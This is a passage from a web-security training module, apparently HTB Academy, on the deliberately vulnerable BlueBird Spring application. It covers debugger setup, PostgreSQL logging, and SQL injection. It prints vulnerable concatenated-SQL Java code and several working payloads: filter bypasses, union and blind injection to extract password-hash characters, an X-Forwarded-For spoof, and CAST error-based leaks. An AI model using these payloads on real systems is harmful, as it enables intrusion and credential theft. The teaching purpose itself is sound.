+<p><img class="md-image" src="../../assets/media/6d/6d543cf1a6ee7fc0.webp" alt="Eclipse IDE showing the Package Explorer with the BlueBird project. Includes JRE System Library [JavaSE-17], source folders for bluebird, controller, model, security, templates, static, and application properties." width="840" height="458" loading="lazy" decoding="async" data-full="../../assets/media/6d/6d543cf1a6ee7fc0.webp" data-caption="Eclipse IDE showing the Package Explorer with the BlueBird project. Includes JRE System Library [JavaSE-17], source folders for bluebird, controller, model, security, templates, static, and application properties."></p>
+<p>The reason the packages have errors is due to missing imports. To resolve this issue, we will import all the dependencies from the decompiled JAR. Go to <code>File &gt; Properties &gt; Java Build Path &gt; Libraries &gt; Modulepath &gt; Add External JARs</code> and add all the JAR files from <code>lib/</code> (created by <code>Fernflower</code> when decompiling). Click <code>Apply and Close</code> once imported.</p>
+<p><img class="md-image" src="../../assets/media/a8/a804d970a50cef85.webp" alt="Eclipse IDE Java Build Path settings for BlueBird project. Libraries tab selected, showing Modulepath with JRE System Library [JavaSE-17]. Options to add JARs, external JARs, variables, libraries, and class folders. Apply and Close buttons." width="1005" height="633" loading="lazy" decoding="async" data-full="../../assets/media/a8/a804d970a50cef85.webp" data-caption="Eclipse IDE Java Build Path settings for BlueBird project. Libraries tab selected, showing Modulepath with JRE System Library [JavaSE-17]. Options to add JARs, external JARs, variables, libraries, and class folders. Apply and Close buttons."></p>
+<p>If you did this step correctly, there should be no more red error signs or underlines on import statements as show in the screenshot below.</p>
+<p><img class="md-image" src="../../assets/media/3e/3ed95ba59035f55f.webp" alt="Eclipse IDE showing BlueBirdApplication.java. The code imports org.springframework.boot.SpringApplication and defines the main class with a SpringApplication.run method. Project structure visible on the left." width="1063" height="561" loading="lazy" decoding="async" data-full="../../assets/media/3e/3ed95ba59035f55f.webp" data-caption="Eclipse IDE showing BlueBirdApplication.java. The code imports org.springframework.boot.SpringApplication and defines the main class with a SpringApplication.run method. Project structure visible on the left."></p>
+<p>At this point we can open up a terminal and run the following command to start the JAR file in <code>remote debugging</code> mode.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">java -Xdebug -Xrunjdwp:transport=dt_socket,address=8000,server=y,suspend=y -jar BlueBird-0.0.1-SNAPSHOT.jar 
+Picked up _JAVA_OPTIONS: -Dawt.useSystemAAFontSettings=on -Dswing.aatext=true
+Listening for transport dt_socket at address: 8000
+</code></pre></div><p>To attach to this, we need to head back to <code>Eclipse</code>, go to <code>Run &gt; Debug Configurations</code> and create a new <code>Remote Java Application</code> with the following settings (should be default):</p>
+<p><img class="md-image" src="../../assets/media/da/da983ffc13e39ef3.webp" alt="Debug Configurations window for a Remote Java Application. Project: BlueBird. Connection type: Standard (Socket Attach). Host: localhost, Port: 8000. Options to allow termination of remote VM. Revert, Apply, Close, and Debug buttons." width="1093" height="705" loading="lazy" decoding="async" data-full="../../assets/media/da/da983ffc13e39ef3.webp" data-caption="Debug Configurations window for a Remote Java Application. Project: BlueBird. Connection type: Standard (Socket Attach). Host: localhost, Port: 8000. Options to allow termination of remote VM. Revert, Apply, Close, and Debug buttons."></p>
+<p>Click <code>Apply</code> and then <code>Debug</code>. If you look at the console, you should see the Spring startup log messages.</p>
+<p><img class="md-image" src="../../assets/media/ed/edf216cfee4de5c1.webp" alt="Terminal output showing Spring Boot application startup. Command to run BlueBird-0.0.1-SNAPSHOT.jar with debug options. Listening on port 8000. Logs indicate application start, repository configuration, and Tomcat server initialization on port 8080." width="1600" height="415" loading="lazy" decoding="async" data-full="../../assets/media/ed/edf216cfee4de5c1.webp" data-caption="Terminal output showing Spring Boot application startup. Command to run BlueBird-0.0.1-SNAPSHOT.jar with debug options. Listening on port 8000. Logs indicate application start, repository configuration, and Tomcat server initialization on port 8080."></p>
+<p>Inside <code>Eclipse</code> click <code>Window &gt; Perspective &gt; Open Perspective &gt; Debug</code> to show the debugging windows. At this point we can place breakpoints in the project and live-debug <code>BlueBird</code>. To to so, right-click on the line number and select <code>Toggle Breakpoint</code>. When this line will be reached, the application will freeze and we can step through execution line by line to see what happens exactly. You can see the values of variables as they change in the <code>Variables</code> window (just make sure the <code>Debug Perspective</code> is open).</p>
+<p><img class="md-image" src="../../assets/media/36/363ef3a35c67a96c.webp" alt="IDE showing AuthController.java with a method for password reset. Includes SQL query to select users by email, validation, and error handling. Variables panel displays current values, including the SQL query." width="1430" height="724" loading="lazy" decoding="async" data-full="../../assets/media/36/363ef3a35c67a96c.webp" data-caption="IDE showing AuthController.java with a method for password reset. Includes SQL query to select users by email, validation, and error handling. Variables panel displays current values, including the SQL query."></p>
+<h2 id="section-4-h2-4" class="anchored">Conclusion</h2>
+<p><code>Live debugging</code> can be a very powerful technique, but it will not always work 100% correctly since we are working with <code>decompiled</code> source code and not with the actual source code. In the end, everybody has their own preferred workstyles, so the best thing is to just try it out and see for yourself.</p>
+</div></section>
+<section class="lesson" id="section-5" data-section="5"><div class="lesson-kicker">Bagian 05</div><h1>Hunting for SQL Errors<a class="anchor" href="#section-5" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-5-h2-1" class="anchored">Enabling PostgreSQL Logging</h2>
+<p>Another way to identify the <code>SQL</code> queries which are run, as well as debug your payloads when developing an exploit is to enable <code>SQL logging</code>.</p>
+<p>To do so in <code>PostgreSQL</code>, we first need to find <code>postgresql.conf</code>. Usually it is located in <code>/etc/postgresql/&lt;version&gt;/main/</code>, but if you can't find it there you can run:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">find / -type f -name postgresql.conf 2&gt;/dev/null
+/etc/postgresql/13/main/postgresql.conf
+</code></pre></div><p>Once we've located the file, we have to make the following changes to the file:</p>
+<ul>
+<li>Change <code>#logging_collector = off</code> to <code>logging_collector = on</code>. This enables the logging collector background process [<a href="https://postgresqlco.nf/doc/en/param/logging_collector/" target="_blank" rel="noopener noreferrer">source</a>].</li>
+<li><code>#log_statement = 'none'</code> to <code>log_statement = 'all'</code>. This makes it so all statement types (SELECT, CREATE, INSERT, ...) are logged [<a href="https://postgresqlco.nf/doc/en/param/log_statement/" target="_blank" rel="noopener noreferrer">source</a>].</li>
+<li>Uncomment <code>#log_directory = '...'</code> to define the directory in which the logfiles will be saved [<a href="https://postgresqlco.nf/doc/en/param/log_directory/" target="_blank" rel="noopener noreferrer">source</a>].</li>
+<li>Uncomment <code>#log_filename = '...'</code> to define the filename in which logfiles will be saved [<a href="https://postgresqlco.nf/doc/en/param/log_filename/" target="_blank" rel="noopener noreferrer">source</a>].</li>
+</ul>
+<p>Once the changes have been saved, restart <code>PostgreSQL</code> like so:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo systemctl restart postgresql
+</code></pre></div><p>At this point, the log file(s) should start appearing in the folder defined by <code>log_directory</code>. We can watch the log messages in near-realtime with the following command:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo watch -n 1 tail &lt;log_directory&gt;/postgresql-2023-02-14_081533.log
+&lt;SNIP&gt;
+2023-02-14 09:06:04.819 EST [22510] bbuser@bluebird LOG:  execute &lt;unnamed&gt;: SELECT * FROM users WHERE username = $1
+2023-02-14 09:06:04.819 EST [22510] bbuser@bluebird DETAIL:  parameters: $1 = 'bmdyy'
+2023-02-14 09:06:10.423 EST [22510] bbuser@bluebird LOG:  execute &lt;unnamed&gt;: SELECT * FROM users WHERE username = $1
+2023-02-14 09:06:10.423 EST [22510] bbuser@bluebird DETAIL:  parameters: $1 = 'admin'
+2023-02-14 09:06:12.999 EST [22510] bbuser@bluebird LOG:  execute &lt;unnamed&gt;: SELECT * FROM users WHERE username = $1
+2023-02-14 09:06:12.999 EST [22510] bbuser@bluebird DETAIL:  parameters: $1 = 'test'
+2023-02-14 09:06:16.688 EST [22510] bbuser@bluebird LOG:  execute &lt;unnamed&gt;: SELECT * FROM users WHERE username = $1
+2023-02-14 09:06:16.688 EST [22510] bbuser@bluebird DETAIL:  parameters: $1 = 'itsmaria'
+</code></pre></div></div></section>
+<section class="lesson" id="section-6" data-section="6"><div class="lesson-kicker">Bagian 06</div><h1>Common Character Bypasses<a class="anchor" href="#section-6" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-6-h2-1" class="anchored">Introduction</h2>
+<p>It is not uncommon to run into <code>character limitations</code> when trying to <code>exploit</code> an otherwise simple <code>SQL injection</code>. Perhaps a developer implemented a <code>whitelist</code> of characters the field is allowed to accept, or perhaps a <code>WAF</code> doesn't like it when you set your "username" to certain strings. In any case, the ability to be flexible with your <code>SQL injection payloads</code> can be very useful.</p>
+<h2 id="section-6-h2-2" class="anchored">Blind SQL Injection</h2>
+<p>To practice <code>SQL injection</code> with a <code>character filter</code>, let's revist the first SQLi vulnerability that we discovered in the <code>Identifying Vulnerabilities</code> section:</p>
+<div class="code-block"><div class="code-head"><span>java</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-java"><span class="hljs-comment">// IndexController.java (Lines 50-76)</span>
+
+<span class="hljs-meta">@GetMapping({"/find-user"})</span>
+<span class="hljs-keyword">public</span> <span class="hljs-type">String</span> <span class="hljs-title function_">findUser</span><span class="hljs-params">(<span class="hljs-meta">@RequestParam</span> String u, Model model, HttpServletResponse response)</span> <span class="hljs-keyword">throws</span> IOException {
+    <span class="hljs-type">Pattern</span> <span class="hljs-variable">p</span> <span class="hljs-operator">=</span> Pattern.compile(<span class="hljs-string">"'|(.*'.*'.*)"</span>);
+    <span class="hljs-type">Matcher</span> <span class="hljs-variable">m</span> <span class="hljs-operator">=</span> p.matcher(u);
+    <span class="hljs-type">String</span> <span class="hljs-variable">u2</span> <span class="hljs-operator">=</span> u.toLowerCase();
+    <span class="hljs-keyword">if</span> (!u2.contains(<span class="hljs-string">" "</span>) &amp;&amp; !m.matches()) {
+        <span class="hljs-keyword">try</span> {
+        <span class="hljs-type">String</span> <span class="hljs-variable">sql</span> <span class="hljs-operator">=</span> <span class="hljs-string">"SELECT * FROM users WHERE username LIKE '%"</span> + u + <span class="hljs-string">"%'"</span>;
+        <span class="hljs-type">List</span> <span class="hljs-variable">users</span> <span class="hljs-operator">=</span> <span class="hljs-built_in">this</span>.jdbcTemplate.query(sql, <span class="hljs-keyword">new</span> <span class="hljs-title class_">BeanPropertyRowMapper</span>(User.class));
+        <span class="hljs-type">UserDetailsImpl</span> <span class="hljs-variable">userDetails</span> <span class="hljs-operator">=</span> (UserDetailsImpl)SecurityContextHolder.getContext().getAuthentication().getPrincipal();
+        model.addAttribute(<span class="hljs-string">"userDetails"</span>, userDetails);
+        model.addAttribute(<span class="hljs-string">"users"</span>, users);
+        <span class="hljs-keyword">return</span> <span class="hljs-string">"find-user"</span>;
+        } <span class="hljs-keyword">catch</span> (BadSqlGrammarException var10) {
+        System.out.println(var10.getSQLException().getMessage());
+        model.addAttribute(<span class="hljs-string">"errorMsg"</span>, <span class="hljs-string">"Invalid search query"</span>);
+        <span class="hljs-keyword">return</span> <span class="hljs-string">"error"</span>;
+        } <span class="hljs-keyword">catch</span> (Exception var11) {
+        var11.printStackTrace();
+        model.addAttribute(<span class="hljs-string">"errorMsg"</span>, <span class="hljs-string">"Invalid search query"</span>);
+        <span class="hljs-keyword">return</span> <span class="hljs-string">"error"</span>;
+        }
+    } <span class="hljs-keyword">else</span> {
+        model.addAttribute(<span class="hljs-string">"errorMsg"</span>, <span class="hljs-string">"Illegal search term"</span>);
+        <span class="hljs-keyword">return</span> <span class="hljs-string">"error"</span>;
+    }
+}
+</code></pre></div><p>The call to <code>.contains(" ")</code> is self-explanatory - we can't use <code>spaces</code> - so let's take a look at the <code>RegEx</code> pattern to better understand what else <code>BlueBird</code> is looking for to count a term as an <code>illegal</code> search term.</p>
+<p>Using <a href="https://regex101.com/" target="_blank" rel="noopener noreferrer">regex101.com</a> to automatically generate an <code>explanation</code> for us, we can see that the pattern is supposed to match <code>single quotes</code> as well as strings with two <code>single quotes</code> somewhere within.</p>
+<p><img class="md-image" src="../../assets/media/4b/4b1144316a88572b.webp" alt="Regex tool showing pattern ('|(.+'.+'.+)) with test strings and explanation." width="1600" height="659" loading="lazy" decoding="async" data-full="../../assets/media/4b/4b1144316a88572b.webp" data-caption="Regex tool showing pattern ('|(.+'.+'.+)) with test strings and explanation."></p>
+<p>Since the <code>u</code> variable is concatenated between two <code>single quotes</code> in <code>IndexController.java</code>, an <code>SQL injection</code> payload would require breaking out with a <code>single quote</code>. Based on the pattern alone, this doesn't seem possible. Unfortunately for the developer, <a href="https://www.javatpoint.com/post/java-matcher-matches-method" target="_blank" rel="noopener noreferrer">Matcher.matches()</a> only returns <code>true</code> if the <code>entire</code> value of <code>u</code> matches the pattern, and not only part of it as he may have assumed. What this means is that while a <code>single quote</code> and strings surrounded by <code>single quotes</code> are detected, we can insert one <code>single quote</code> into a payload without matching the <code>RegEx</code> pattern.</p>
+<p>Let's put this assumption to the test by running various payloads against the RegEx pattern. To do so we can create a short Java program like this one:</p>
+<p><img class="md-image" src="../../assets/media/91/9172d706ed814057.webp" alt="Java program using regex to match input strings. Outputs &quot;true&quot; or &quot;false&quot; based on matches." width="1600" height="641" loading="lazy" decoding="async" data-full="../../assets/media/91/9172d706ed814057.webp" data-caption="Java program using regex to match input strings. Outputs &quot;true&quot; or &quot;false&quot; based on matches."></p>
+<p>Entering <code>a'</code> into the <code>"Find User"</code> search bar results in a <code>"Invalid search query"</code> error, but if we try <code>a'--</code> we should see that we successfully injected our payload into the <code>SQL query</code>.</p>
+<p><img class="md-image" src="../../assets/media/72/72bb8b55a340f4e7.webp" alt="Web page showing user search results for Maria Petrova with a URL query find-user?u=a'--. Sidebar includes navigation and security trends like SQL Injection." width="1357" height="558" loading="lazy" decoding="async" data-full="../../assets/media/72/72bb8b55a340f4e7.webp" data-caption="Web page showing user search results for Maria Petrova with a URL query find-user?u=a'--. Sidebar includes navigation and security trends like SQL Injection."></p>
+<p>We can verify the injection completely by live-debugging the application and setting a breakpoint at the <code>findUser()</code> function in <code>IndexController.java</code> to see the full SQL query that is run:</p>
+<p><img class="md-image" src="../../assets/media/b0/b0794848556c0d89.webp" alt="Java code for user search with SQL query vulnerability highlighted. Uses regex to validate input and queries database for usernames." width="1364" height="709" loading="lazy" decoding="async" data-full="../../assets/media/b0/b0794848556c0d89.webp" data-caption="Java code for user search with SQL query vulnerability highlighted. Uses regex to validate input and queries database for usernames."></p>
+<p>Unfortunately, payloads such as <code>' and 1=1--</code> still fail, due to the <code>spaces</code>. This is very easy to work around however. We can simply replace all spaces with PostgreSQL’s multi-line empty comments (<code>/**/</code>), as the query will evaluate it to a space character and the query should still work. So we can try the payload <code>'/**/and/**/1=1--</code>, and see that it works.</p>
+<p><img class="md-image" src="../../assets/media/29/2918a2f5b7fcd31a.webp" alt="Web page displaying user search results with profiles. URL query includes encoded parameters. Sidebar shows navigation and security trends like SQL Injection." width="1358" height="620" loading="lazy" decoding="async" data-full="../../assets/media/29/2918a2f5b7fcd31a.webp" data-caption="Web page displaying user search results with profiles. URL query includes encoded parameters. Sidebar shows navigation and security trends like SQL Injection."></p>
+<h2 id="section-6-h2-3" class="anchored">Union-Based SQL Injection</h2>
+<p>At this point we have a <code>PoC</code> for <code>blind SQL injection</code>, but we don't have to stop there. Coming back to the <code>single quotes</code>, we can get around this filter by expressing strings differently. <code>PostgreSQL</code> allows you to use <code>two dollar-signs</code> to mark the start and end-points of a string for better readability, and we can use this to get around the <code>RegEx</code> pattern matching <code>single quotes</code> and develop a <code>PoC</code> payload for <code>union-based SQL injection</code>.</p>
+<p>So we would want to try the payload <code>' union select '1','2','3'--</code>, but after replacing <code>spaces</code> and <code>single quotes</code> it would look like: <code>'/**/union/**/select/**/$$1$$,$$2$$,$$3$$--</code>. After submitting this we get an <code>"Invalid Search Query"</code> error. Taking a look at the <code>PostgreSQL</code> logs (which we previously enabled) we can see that the statement failed because the first and second selects have a different number of columns.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">tail /opt/bluebird/pg_log/postgresql-2023-02-15_052440.log
+&lt;SNIP&gt;
+2023-02-15 06:27:18.389 EST [14374] bbuser@bluebird ERROR:  each UNION query must have the same number of columns at character 67
+2023-02-15 06:27:18.389 EST [14374] bbuser@bluebird STATEMENT:  SELECT * FROM users WHERE username LIKE '%'/**/union/**/select/**/$$1$$,$$2$$,$$3$$--%'
+&lt;SNIP&gt;
+</code></pre></div><p>We can check the code to find the correct number of columns, or we can simply keep adding one until we succeed. Either way, the correct number of columns is <code>6</code> and so once we try the payload <code>'/**/union/**/select/**/$$1$$,$$2$$,$$3$$,$$4$$,$$5$$,$$6$$--</code> we should see that the <code>union-based SQL injection</code> was successful!</p>
+<p><img class="md-image" src="../../assets/media/d2/d2b5d3a96f6083c0.webp" alt="Web page showing user search results with profiles. URL query includes encoded SQL injection attempt. Sidebar contains navigation options." width="1036" height="689" loading="lazy" decoding="async" data-full="../../assets/media/d2/d2b5d3a96f6083c0.webp" data-caption="Web page showing user search results with profiles. URL query includes encoded SQL injection attempt. Sidebar contains navigation options."></p>
+<h2 id="section-6-h2-4" class="anchored">Comparative Precomputation (Blind SQLi)</h2>
+<p>Although we already proved that <code>union-based SQL injection</code> is possible in this specific case, let's pretend that we were restricted to <code>blind SQL injection</code> for a moment. Using typical algorithms to dump characters from the database, <code>7 requests</code> are required per character on average (e.g. the <code>bisection</code> algorithm that <a href="https://sqlmap.org/" target="_blank" rel="noopener noreferrer">sqlmap</a> uses). In some cases however, it may be possible to (blindly) dump <code>1 or more characters per request</code>.</p>
+<p>Take the following payload for example:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-string">' AND id=(SELECT ASCII(SUBSTRING(password,1,1)) FROM users WHERE username='</span>itsmaria<span class="hljs-string">')--
+</span></code></pre></div><p>It will only match one user, and that is the user whose <code>id</code> equals the <code>ascii value</code> of the <code>first character</code> of <code>itsmaria's password</code>. If we swap out the <code>spaces</code> and <code>single quotes</code> to bypass the character filters, our payload will look like this:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-string">'/**/AND/**/id=(SELECT/**/ASCII(SUBSTRING(password,1,1))/**/FROM/**/users/**/WHERE/**/username=$$itsmaria$$)--
+</span></code></pre></div><p>If we try it out, we should see the user with ID <code>36</code> appear, which corresponds to the character <code>$</code>. This is expected, since the password hashes are stored as <code>bcrypt</code> hashes which have the format <code>$2b$12$...</code>, so we now have a <code>blind SQL injection PoC</code> which can dump <code>one character per request</code>.</p>
+<p><img class="md-image" src="../../assets/media/9b/9b7ef8495fc88213.webp" alt="Web page displaying user search results for &quot;Frank Mcculley&quot; with developer tools open, showing HTML and CSS for a profile link. URL query includes encoded SQL injection attempt." width="1265" height="698" loading="lazy" decoding="async" data-full="../../assets/media/9b/9b7ef8495fc88213.webp" data-caption="Web page displaying user search results for &quot;Frank Mcculley&quot; with developer tools open, showing HTML and CSS for a profile link. URL query includes encoded SQL injection attempt."></p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: For the purposes of this module, you pretty much have to test exploits against the live website over port 8080. In the real world you <code>always want to test/develop exploits locally</code> before running them against any production sites. Ideally, changing IP/PORT should be the only changes you have to make.</p>
+    </div>
+</div>
+<h2 id="section-6-h2-5" class="anchored">Challenge</h2>
+<p>As an extra challenge, write a simple Python script which automatically encodes payloads for you. A further step could be that it also sends the query and returns the output.</p>
+</div></section>
+<section class="lesson" id="section-7" data-section="7"><div class="lesson-kicker">Bagian 07</div><h1>Error-Based SQL Injection<a class="anchor" href="#section-7" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-7-h2-1" class="anchored">Introduction</h2>
+<p><code>Error-based SQL injection</code> is an <code>in-band</code> technique where attackers use <code>database error messages</code> to exfiltrate data. In this section will we go through an <code>error-based SQL injection</code> in <code>BlueBird</code> to better understand this technique.</p>
+<h2 id="section-7-h2-2" class="anchored">A Closer Look at the SQL Injection in /forgot</h2>
+<p>You may remember the second vulnerability that we discovered earlier had some interesting exception handling which returned a <code>stacktrace</code> or a generic error message depending on the client IP:</p>
+<div class="code-block"><div class="code-head"><span>java</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-java"><span class="hljs-comment">// AuthController.java (Lines 121-164)</span>
+
+<span class="hljs-meta">@PostMapping({"/forgot"})</span>
+<span class="hljs-keyword">public</span> <span class="hljs-type">String</span> <span class="hljs-title function_">forgotPOST</span><span class="hljs-params">(<span class="hljs-meta">@RequestParam</span> String email, Model model, HttpServletRequest request, HttpServletResponse response)</span> <span class="hljs-keyword">throws</span> IOException {
+    <span class="hljs-keyword">if</span> (email.isEmpty()) {
+        response.sendRedirect(<span class="hljs-string">"/forgot?e=Please+fill+out+all+fields"</span>);
+        <span class="hljs-keyword">return</span> <span class="hljs-literal">null</span>;
+    } <span class="hljs-keyword">else</span> {
+        <span class="hljs-type">Pattern</span> <span class="hljs-variable">p</span> <span class="hljs-operator">=</span> Pattern.compile(<span class="hljs-string">"^.*@[A-Za-z]*\\.[A-Za-z]*$"</span>);
+        <span class="hljs-type">Matcher</span> <span class="hljs-variable">m</span> <span class="hljs-operator">=</span> p.matcher(email);
+        <span class="hljs-keyword">if</span> (!m.matches()) {
+        response.sendRedirect(<span class="hljs-string">"/forgot?e=Invalid+email!"</span>);
+        <span class="hljs-keyword">return</span> <span class="hljs-literal">null</span>;
+        } <span class="hljs-keyword">else</span> {
+        <span class="hljs-keyword">try</span> {
+            <span class="hljs-type">String</span> <span class="hljs-variable">sql</span> <span class="hljs-operator">=</span> <span class="hljs-string">"SELECT * FROM users WHERE email = '"</span> + email + <span class="hljs-string">"'"</span>;
+            <span class="hljs-type">User</span> <span class="hljs-variable">user</span> <span class="hljs-operator">=</span> (User)<span class="hljs-built_in">this</span>.jdbcTemplate.queryForObject(sql, <span class="hljs-keyword">new</span> <span class="hljs-title class_">BeanPropertyRowMapper</span>(User.class));
+            <span class="hljs-type">Long</span> <span class="hljs-variable">var10000</span> <span class="hljs-operator">=</span> user.getId();
+            <span class="hljs-type">String</span> <span class="hljs-variable">passwordResetHash</span> <span class="hljs-operator">=</span> DigestUtils.md5DigestAsHex((<span class="hljs-string">""</span> + var10000 + <span class="hljs-string">":"</span> + user.getEmail() + <span class="hljs-string">":"</span> + user.getPassword()).getBytes());
+            var10000 = user.getId();
+            <span class="hljs-type">String</span> <span class="hljs-variable">passwordResetLink</span> <span class="hljs-operator">=</span> <span class="hljs-string">"https://bluebird.htb/reset?uid="</span> + var10000 + <span class="hljs-string">"&amp;code="</span> + passwordResetHash;
+            logger.error(<span class="hljs-string">"TODO- Send email with link ["</span> + passwordResetLink + <span class="hljs-string">"]"</span>);
+            response.sendRedirect(<span class="hljs-string">"/forgot?e=Please+check+your+email+for+the+password+reset+link"</span>);
+            <span class="hljs-keyword">return</span> <span class="hljs-literal">null</span>;
+        } <span class="hljs-keyword">catch</span> (EmptyResultDataAccessException var11) {
+            response.sendRedirect(<span class="hljs-string">"/forgot?e=Email+does+not+exist"</span>);
+            <span class="hljs-keyword">return</span> <span class="hljs-literal">null</span>;
+        } <span class="hljs-keyword">catch</span> (Exception var12) {
+            <span class="hljs-type">String</span> <span class="hljs-variable">ipAddress</span> <span class="hljs-operator">=</span> request.getHeader(<span class="hljs-string">"X-FORWARDED-FOR"</span>);
+            <span class="hljs-keyword">if</span> (ipAddress == <span class="hljs-literal">null</span>) {
+                ipAddress = request.getRemoteAddr();
+            }
+
+            <span class="hljs-keyword">if</span> (ipAddress.equals(<span class="hljs-string">"127.0.1.1"</span>)) {
+                model.addAttribute(<span class="hljs-string">"errorMsg"</span>, var12.getMessage());
+                model.addAttribute(<span class="hljs-string">"errorStackTrace"</span>, Arrays.toString(var12.getStackTrace()));
+            } <span class="hljs-keyword">else</span> {
+                model.addAttribute(<span class="hljs-string">"errorMsg"</span>, <span class="hljs-string">"500 Internal Server Error"</span>);
+                model.addAttribute(<span class="hljs-string">"errorStackTrace"</span>, <span class="hljs-string">"Something happened on our side. Please try again later."</span>);
+            }
+
+            <span class="hljs-keyword">return</span> <span class="hljs-string">"error"</span>;
+        }
+        }
+    }
+}
+</code></pre></div><p>Let's throw a typical <code>' or 1=1--</code> injection at it to see what happens.</p>
+<p><img class="md-image" src="../../assets/media/47/478eaad61c11ace5.webp" alt="BlueBird forgot password page with email input field, submit button, and &quot;Invalid email!&quot; error message." width="904" height="271" loading="lazy" decoding="async" data-full="../../assets/media/47/478eaad61c11ace5.webp" data-caption="BlueBird forgot password page with email input field, submit button, and &quot;Invalid email!&quot; error message."></p>
+<p>We should get an <code>Invalid email!</code> error, since the <code>RegEx</code> pattern failed to match. Taking a closer look at the <code>RegEx</code> pattern, we can see that it is quite a loose one which simply looks for <code>&lt;CHARS&gt;@&lt;CHARS&gt;.&lt;CHARS&gt;</code>. We can match this quite easily while still providing an <code>SQL injection</code> payload by appending <code>--@bluebird.htb</code> as a comment.</p>
+<p><img class="md-image" src="../../assets/media/50/506af1378786ba48.webp" alt="Regex tool testing email pattern ^.*@[A-Za-z]*\.[A-Za-z]*$ with test strings and explanation. Shows matches and match information." width="1314" height="517" loading="lazy" decoding="async" data-full="../../assets/media/50/506af1378786ba48.webp" data-caption="Regex tool testing email pattern ^.*@[A-Za-z]*\.[A-Za-z]*$ with test strings and explanation. Shows matches and match information."></p>
+<p>So let's try the injection again, this time with the payload <code>' or 1=1--@bluebird.htb</code>.</p>
+<p><img class="md-image" src="../../assets/media/c8/c898d3ca92e95899.webp" alt="BlueBird error page displaying &quot;500 Internal Server Error&quot; with message: &quot;Something happened on our side. Please try again later.&quot;" width="1118" height="366" loading="lazy" decoding="async" data-full="../../assets/media/c8/c898d3ca92e95899.webp" data-caption="BlueBird error page displaying &quot;500 Internal Server Error&quot; with message: &quot;Something happened on our side. Please try again later.&quot;"></p>
+<p>This time we got the generic error message as a response. If you recall from the code above, this response is served to all clients who don't have the IP address <code>127.0.1.1</code>, which is likely for local debugging. Regarding the IP check, the developers have made a very common mistake. The <a href="https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/X-Forwarded-For" target="_blank" rel="noopener noreferrer">X-Forwarded-For</a> header is first checked to see if it was provided. This is a header which proxies use to note the original client IP. The problem is that since the header is provided from the client (proxy), we as attackers can supply whatever value we want.</p>
+<p>To know more about Host header attacks, check the <a href="https://academy.hackthebox.com/module/189/section/2012" target="_blank" rel="noopener noreferrer">Introduction to Host Header Attacks</a> section from the <a href="https://academy.hackthebox.com/module/details/189" target="_blank" rel="noopener noreferrer">Abusing HTTP Misconfigurations</a> module.</p>
+<p>Knowing this, we can try sending the same payload again, except this time intercept the request with <code>Burp</code> and add the <code>X-Forwarded-For</code> header:</p>
+<p><img class="md-image" src="../../assets/media/f0/f003dd32b7eb9e46.webp" alt="HTTP POST request to localhost:8080/forgot with headers and body. Includes X-Forwarded-For: 127.0.0.1 and an encoded email parameter." width="997" height="491" loading="lazy" decoding="async" data-full="../../assets/media/f0/f003dd32b7eb9e46.webp" data-caption="HTTP POST request to localhost:8080/forgot with headers and body. Includes X-Forwarded-For: 127.0.0.1 and an encoded email parameter."></p>
+<p>After forwarding the request, we should get a more verbose response from the server, including the stack trace.</p>
+<p><img class="md-image" src="../../assets/media/2d/2dd2e2b737dc3354.webp" alt="BlueBird error page displaying &quot;Incorrect result size: expected 1, actual 362&quot; with a detailed Java stack trace." width="1587" height="831" loading="lazy" decoding="async" data-full="../../assets/media/2d/2dd2e2b737dc3354.webp" data-caption="BlueBird error page displaying &quot;Incorrect result size: expected 1, actual 362&quot; with a detailed Java stack trace."></p>
+<p>This time we should see an error message like this show up. In this case specifically, there was an error since all rows from the <code>users</code> table were returned when only one was expected, but the more interesting point is that the error messages are returned to us.</p>
+<h2 id="section-7-h2-3" class="anchored">Exploiting the SQL Injection</h2>
+<p>Next let's try and force <code>PostgreSQL</code> to run into an error and reveal information in the message returned to us. A popular technique when it comes to <code>error-based SQL injection</code> is casting a unsuitable <code>STRING</code> to an <code>INT</code> because the value will be displayed in the error message. To test this out, we can use the payload <code>' and 0=CAST((SELECT VERSION()) AS INT)--@bluebird.htb</code> to try and leak the version of the database.</p>
+<p><img class="md-image" src="../../assets/media/c4/c4bfff7cd166b587.webp" alt="BlueBird error page with SQL error message showing invalid input syntax for integer. Includes attempted SQL injection and PostgreSQL version details, followed by a Java stack trace." width="1590" height="830" loading="lazy" decoding="async" data-full="../../assets/media/c4/c4bfff7cd166b587.webp" data-caption="BlueBird error page with SQL error message showing invalid input syntax for integer. Includes attempted SQL injection and PostgreSQL version details, followed by a Java stack trace."></p>
+<p>This time you will notice something interesting in the error message. <code>PostgreSQL</code> fails to convert <code>VERSION()</code> to an <code>INT</code> as expected and so it prints the value out in the error message which is returned to us.</p>
+<p>The same technique can be used to leak pretty much anything from the database; you just need to get creative. For example, we can get one table name like this:</p>
